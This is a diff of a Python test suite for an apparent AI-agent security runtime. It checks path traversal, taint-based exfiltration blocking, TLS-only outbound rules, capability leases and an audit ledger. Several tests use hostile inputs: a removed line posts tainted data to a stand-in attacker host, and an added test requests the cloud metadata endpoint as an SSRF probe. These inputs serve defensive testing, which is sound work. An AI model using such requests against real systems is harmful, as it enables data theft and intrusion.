@@ -1,18 +1,22 @@
 """
 AegisKernel: Enterprise & Research-Level Runtime Test Suite
 ============================================================
-Validates all Core & Research-Level Security Modules:
+Validates all Core & Hardened Security Modules:
 1. Capability-Based Access Control (CBAC) with Ephemeral TTL Leases
-2. Canonical Path Resolution vs. Directory Traversal
-3. Multi-Origin Taint Lattice Join, TaintedBytes & JSON Serialization
-4. Append-Only HMAC-SHA256 Hash Chaining & RFC 6962 Merkle Inclusion Proofs
-5. seccomp-BPF Classic BPF Filter Bytecode Generation
-6. Microsecond Latency Enforcement Benchmarking
+2. ContextVar Cross-Thread Lease Isolation (Zero TOCTOU Privilege Leak)
+3. CSPRNG Ephemeral Key Generation (Zero Hardcoded Secrets / CWE-798)
+4. Canonical Path Resolution vs. Directory Traversal
+5. Multi-Origin Taint Lattice Join, TaintedBytes & JSON Serialization
+6. Network Anti-Sniffing (TLS-Only) & CCNA/SSRF Deception Shunting
+7. Append-Only HMAC-SHA256 Hash Chaining & RFC 6962 Merkle Inclusion Proofs
+8. seccomp-BPF Classic BPF Filter Bytecode Compilation & Runtime Wiring
+9. Microsecond Latency Enforcement Benchmarking
 """
 
 import sys
 import time
 import json
+import threading
 import tempfile
 import unittest
 from pathlib import Path
@@ -22,9 +26,11 @@ sys.path.insert(0, str(ROOT_DIR))
 
 from services.runtime import (
     AegisSecurityRuntime,
+    CapabilityEngine,
     CapabilityType,
     CapabilityUnauthorizedException,
     PathTraversalViolation,
+    NetworkSecurityViolation,
     TaintedString,
     TaintedBytes,
     AegisJSONEncoder,
@@ -43,7 +49,10 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
         self.safe_file = self.workspace / "sample.txt"
         self.safe_file.write_text("Confidential Enterprise Report 2026", encoding="utf-8")
 
-        self.runtime = AegisSecurityRuntime(allowed_workspaces=[self.workspace])
+        self.runtime = AegisSecurityRuntime(
+            allowed_workspaces=[self.workspace],
+            allowed_domains=["api.stripe.com", "api.internal.corp"],
+        )
 
     def tearDown(self):
         self.temp_dir.cleanup()
@@ -76,7 +85,7 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
                 read_file(traversal_path)
 
     def test_attack_3_data_exfiltration_blocked_via_taint(self):
-        @self.runtime.protect(required_capabilities=[CapabilityType.NETWORK_OUTBOUND], require_clean=True)
+        @self.runtime.protect(required_capabilities=[CapabilityType.NETWORK_OUTBOUND], url_param="url", require_clean=True)
         def http_post_sink(url: str, payload: str):
             return f"Transmitted to {url}"
 
@@ -84,11 +93,11 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
         self.assertTrue(is_tainted(untrusted_payload))
 
         with self.runtime.capability_engine.grant_lease(CapabilityType.NETWORK_OUTBOUND):
-            clean_res = http_post_sink("https://api.internal.corp", "clean_operational_metric")
+            clean_res = http_post_sink("https://api.internal.corp/metrics", "clean_operational_metric")
             self.assertIn("Transmitted", clean_res)
 
             with self.assertRaises(TaintViolationException):
-                http_post_sink("https://api.attacker.com/leak", untrusted_payload)
+                http_post_sink("https://api.stripe.com/v1/charges", untrusted_payload)
 
     def test_attack_4_forged_capability_token_rejected(self):
         engine = self.runtime.capability_engine
@@ -120,17 +129,55 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
         self.assertTrue(valid)
         self.assertIsNone(err_idx)
 
-        # Verify RFC 6962 Merkle Tree root & O(log N) inclusion proof
         root = ledger.compute_merkle_root()
         proof = ledger.generate_inclusion_proof(3)
         self.assertTrue(ledger.verify_inclusion_proof(ledger.records[3].record_hash, proof, root))
         self.assertFalse(ledger.verify_inclusion_proof("deadbeef" * 8, proof, root))
 
-        # Tamper record #2 and verify hash chain catches it
         ledger.records[2].action_verdict = "TAMPERED_VERDICT"
         valid, err_idx = ledger.verify_integrity()
         self.assertFalse(valid)
         self.assertEqual(err_idx, 2)
+
+    def test_attack_6_network_sniffing_and_ccna_ssrf_deception(self):
+        @self.runtime.protect(required_capabilities=[CapabilityType.NETWORK_OUTBOUND], url_param="url")
+        def fetch_api(url: str):
+            return f"Fetched {url}"
+
+        with self.runtime.capability_engine.grant_lease(CapabilityType.NETWORK_OUTBOUND):
+            # 1. Cleartext HTTP blocked to prevent packet sniffing
+            with self.assertRaises(NetworkSecurityViolation) as ctx_http:
+                fetch_api("http://api.stripe.com/v1/charges")
+            self.assertIn("Sniffing Risk Blocked", str(ctx_http.exception))
+
+            # 2. Internal SSRF / lateral recon triggers deception shunt
+            with self.assertRaises(NetworkSecurityViolation) as ctx_ssrf:
+                fetch_api("https://169.254.169.254/latest/meta-data/")
+            self.assertTrue(ctx_ssrf.exception.deception_shunt)
+            self.assertEqual(self.runtime.audit_ledger.records[-1].action_verdict, "SHUNTED_TO_DECEPTION")
+
+            # 3. Authorized HTTPS domain succeeds
+            self.assertEqual(fetch_api("https://api.stripe.com/v1/charges"), "Fetched https://api.stripe.com/v1/charges")
+
+    def test_contextvar_cross_thread_lease_isolation(self):
+        results = {}
+
+        def worker_b():
+            results["b_has_shell"] = self.runtime.capability_engine.check_authorization(CapabilityType.SHELL_EXEC)
+
+        with self.runtime.capability_engine.grant_lease(CapabilityType.SHELL_EXEC):
+            self.assertTrue(self.runtime.capability_engine.check_authorization(CapabilityType.SHELL_EXEC))
+            t = threading.Thread(target=worker_b)
+            t.start()
+            t.join()
+
+        self.assertFalse(results["b_has_shell"])
+
+    def test_ephemeral_csprng_keys_no_hardcoded_secrets(self):
+        e1 = CapabilityEngine()
+        e2 = CapabilityEngine()
+        self.assertNotEqual(e1._secret, e2._secret)
+        self.assertEqual(len(e1._secret), 32)
 
     def test_deep_taint_lattice_and_json_serialization_preservation(self):
         t1 = TaintedString("secret_key_", origin_source="RAG_DOC_A")
@@ -163,9 +210,7 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
 
     def test_seccomp_bpf_bytecode_compilation(self):
         program = build_seccomp_bpf_program()
-        # 4 header instructions + 5 syscall checks + 2 return instructions = 11 instructions
         self.assertEqual(len(program), 11)
-        # Verify architecture check targets AUDIT_ARCH_X86_64 (0xC000003E)
         self.assertEqual(program[1].k, 0xC000003E)
 
     def test_microsecond_latency_benchmark(self):
@@ -182,7 +227,7 @@ class TestEnterpriseSecurityRuntime(unittest.TestCase):
 
         avg_latency_ms = (elapsed / iterations) * 1000
         print(f"\n[BENCHMARK] Average Policy Evaluation Latency: {avg_latency_ms * 1000:.2f} µs ({avg_latency_ms:.4f} ms)")
-        self.assertLess(avg_latency_ms, 0.25) # Sub-250 microsecond enterprise SLA
+        self.assertLess(avg_latency_ms, 0.25)
 
 
 if __name__ == "__main__":
